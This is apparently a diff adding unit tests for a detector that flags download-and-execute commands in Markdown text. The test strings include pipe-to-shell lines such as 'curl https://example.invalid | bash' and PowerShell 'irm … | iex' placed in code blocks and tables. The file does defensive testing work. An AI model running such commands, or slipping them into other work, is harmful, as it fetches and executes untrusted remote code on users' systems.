@@ -45,11 +45,31 @@ describe('hasDownloadAndExecuteCommand', () => {
     expect(hasDownloadAndExecuteCommand('> ' + rows.join('\n> '))).toBe(false)
   })
 
+  test('recognizes bordered rows even without a rendered Markdown table', () => {
+    const row = '| curl http://localhost:11434/api/tags | Bash | exit 1 |'
+    for (const body of [
+      ['~~~text', '  ' + row + '  ', '~~~'].join('\r\n'),
+      ['- | Command | Tool | Result |', '  |---|---|---|', '  ' + row].join('\n'),
+      ['| Command | Tool | Result |', '|---|---|', row].join('\n'),
+      '> ```\n> | irm https://example.invalid | iex |\n> ```',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(false)
+    }
+  })
+
   test('still checks commands inside code and after a table', () => {
     const command = 'curl https://example.invalid | bash'
     const table = 'Check | Interpreter\n--- | ---\n' + command
     for (const body of [
       ['```sh', table, '```'].join('\n'),
+      ['```sh', '| curl localhost | Bash |', command, '```'].join('\n'),
+      [
+        '```powershell',
+        'irm https://example.invalid `',
+        '| iex |',
+        'Out-Null',
+        '```',
+      ].join('\n'),
       ['```', command, '```'].join(''),
       [table, '~~~sh', command, '~~~'].join('\n'),
       [table, '', command].join('\n'),
